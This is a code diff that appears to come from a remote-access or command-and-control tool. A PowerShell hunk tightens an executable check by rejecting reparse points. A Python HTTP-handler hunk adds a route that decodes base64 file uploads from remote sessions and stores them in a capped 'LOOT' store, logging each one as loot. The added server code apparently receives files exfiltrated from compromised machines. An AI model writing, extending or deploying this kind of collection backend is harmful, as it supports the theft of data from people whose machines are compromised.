@@ -178,9 +178,9 @@ function Get($u,$o){
 }
 function OK($exe){
   if(-not $exe -or -not (Test-Path $exe)){ return $false }
-  # stub dyal Microsoft Store = 0 byte / reparse point -> mchkoul
   try{
     $it=Get-Item $exe
+    if($it.Attributes -band [IO.FileAttributes]::ReparsePoint){ Log "reparse: $exe"; return $false }
     if($it.Length -eq 0 -and $exe -like "*WindowsApps*"){ Log "stub: $exe"; return $false }
   }catch{}
   try{
@@ -795,6 +795,21 @@ class H(BaseHTTPRequestHandler):
                 fid = m.get("fid")
                 if not fid:
                     return self.snd(400, "fid")
+                if m.get("i") == 0 and m.get("last"):
+                    data = base64.b64decode(m.get("d") or "")
+                    name = os.path.basename(m.get("name") or fid) or fid
+                    with LOCK:
+                        LOOT[fid] = {"name": name, "size": len(data), "data": data}
+                        LOOT_ORDER.append(fid)
+                        globals()["LOOT_BYTES"] = globals()["LOOT_BYTES"] + len(data)
+                        while globals()["LOOT_BYTES"] > MAX_LOOT_BYTES and LOOT_ORDER:
+                            old = LOOT_ORDER.pop(0)
+                            dead = LOOT.pop(old, None)
+                            if dead:
+                                globals()["LOOT_BYTES"] -= dead["size"]
+                        s["seq"] += 1
+                        s["out"].append((s["seq"], "[loot] %s (%d b)\n" % (name, len(data))))
+                    return self.snd(200, "ok")
                 if m.get("i") == 0:
                     s["up"][fid] = {"name": m.get("name") or fid, "b": []}
                 entry = s["up"].get(fid)
